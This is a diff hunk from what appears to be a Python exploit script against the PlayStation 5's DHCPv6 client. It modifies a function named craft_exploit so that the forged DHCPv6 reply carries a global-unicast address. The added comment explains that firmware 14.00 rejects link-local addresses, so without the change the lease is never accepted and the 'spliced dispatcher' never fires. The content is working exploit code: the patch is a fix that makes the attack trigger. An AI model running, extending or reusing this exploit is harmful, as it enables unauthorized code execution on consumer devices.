@@ -554,7 +554,12 @@ def craft_exploit(N, txid, cid, iaid, message, fw):
     opt_sid = dhcp6_option(OPT_SERVERID, server_duid())
     ia_data = iaid + struct.pack('>II', 3600, 5400)
     ia_data += struct.pack('>HH', OPT_IA_ADDR, 24)
-    ia_data += b'\xfe\x80\x00\x00' + b'\x00' * 12 + b'\x00\x00\x00\x01'
+    # Global-unicast IA_ADDR (2001:db8::1). 14.00's dhcp6_recv OPT_IA_ADDR accept
+    # gate requires (addr[0] & 0xe0) == 0x20; a link-local fe80:: is rejected, so
+    # the PS5 never accepts the lease, never re-arms the timer, and the spliced
+    # dispatcher never fires. Matches the global address craft_oob_advertise and
+    # craft_short_reply already use.
+    ia_data += b'\x20\x01\x0d\xb8' + b'\x00' * 12 + b'\x00\x00\x00\x01'
     ia_data += struct.pack('>II', 300, 600)
     opt_ia = dhcp6_option(OPT_IA_NA, ia_data)
     opt_st = dhcp6_option(OPT_STATUS, struct.pack('>H', 0))
